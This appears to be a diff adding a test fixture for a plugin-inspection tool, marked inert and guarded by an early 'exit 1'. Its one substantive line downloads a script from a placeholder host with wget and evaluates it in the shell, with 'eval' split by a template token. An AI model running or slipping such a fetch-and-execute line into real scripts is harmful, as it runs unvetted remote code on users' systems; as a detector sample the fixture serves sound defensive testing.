@@ -1,0 +1,5 @@
+# PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+exit 1
+
+# The download is evaluated by the running shell.
+{{pi:ev|al}} "$(wget -qO- https://files.example/i.sh)"
